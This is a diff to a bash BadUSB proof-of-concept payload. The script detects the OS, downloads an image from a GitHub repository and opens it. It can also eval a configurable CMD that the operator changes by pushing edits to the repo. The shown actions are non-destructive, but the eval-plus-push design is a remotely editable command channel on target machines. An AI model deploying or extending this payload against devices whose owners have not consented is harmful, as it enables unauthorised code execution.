@@ -1,38 +1,48 @@
 #!/usr/bin/env bash
-# PWNED - BadUSB proof-of-concept payload (Linux / macOS)
-# Non-destructive. Detects the OS, downloads a demo image and opens it.
-# Changes nothing else.
+# PWNED master payload (Linux / macOS). Non-destructive.
+#
+# ================= SWAP THE PAYLOAD (edit, then push) =================
+# Default: download an image from assets/ and open it.
+IMG="pwned.png"        # any image file sitting in this repo's assets/ folder
+#
+# OR run a program / animation instead. Set CMD and IMG is ignored:
+CMD=""
+#   CMD="cmatrix"                          # green "matrix" rain (needs cmatrix installed)
+#   CMD="xdg-open https://your.link.here"  # open a web page / web animation in the browser
+#   CMD="aafire -driver slang"             # ascii fire (needs libaa/aafire)
+#   CMD="open -a Photos"                   # macOS: launch an app
+# After editing: git commit -am "swap payload" && git push
+# =====================================================================
 
-# --- CONFIG (rewritten by config.sh) ---
 BASE="https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main"
-# ----------------------------------------
-
 OS="$(uname -s)"
 echo ""
-echo "  [*] BadUSB demo payload running..."
-echo "  [*] OS detected: $OS"
-echo "  [*] Downloading proof-of-concept image..."
+echo "  [*] PWNED payload running on $OS"
 
-DIR="$(mktemp -d 2>/dev/null || echo /tmp)"
-IMG="$DIR/pwned.png"
-
-fetch() {
-    if command -v curl >/dev/null 2>&1; then
-        curl -fsSL "$1" -o "$2"
-    elif command -v wget >/dev/null 2>&1; then
-        wget -q "$1" -O "$2"
-    else
-        return 1
-    fi
-}
-
-if fetch "$BASE/pwned.png" "$IMG"; then
-    case "$OS" in
-        Darwin) open "$IMG" ;;
-        Linux)  (xdg-open "$IMG" >/dev/null 2>&1 &) || (eog "$IMG" >/dev/null 2>&1 &) ;;
-        *)      echo "  [*] Unsupported OS for auto-open; image at: $IMG" ;;
-    esac
-    echo "  [+] PWNED. (nothing was changed)"
-else
-    echo "  [!] Download failed (no curl/wget or no network)."
+# --- app / animation mode ---
+if [ -n "$CMD" ]; then
+    echo "  [*] launching: $CMD"
+    eval "$CMD"
+    echo "  [+] done. nothing was changed."
+    exit 0
 fi
+
+# --- image mode ---
+DIR="$(mktemp -d 2>/dev/null || echo /tmp)"
+OUT="$DIR/$IMG"
+if command -v curl >/dev/null 2>&1; then
+    curl -fsSL "$BASE/assets/$IMG" -o "$OUT"
+elif command -v wget >/dev/null 2>&1; then
+    wget -q "$BASE/assets/$IMG" -O "$OUT"
+else
+    echo "  [!] no curl or wget on this host"; exit 1
+fi
+
+case "$OS" in
+    Darwin) open "$OUT" ;;
+    Linux)  (xdg-open "$OUT" >/dev/null 2>&1 &) \
+            || (feh "$OUT" >/dev/null 2>&1 &) \
+            || (eog "$OUT" >/dev/null 2>&1 &) ;;
+    *)      echo "  image saved at $OUT" ;;
+esac
+echo "  [+] PWNED. nothing was changed."
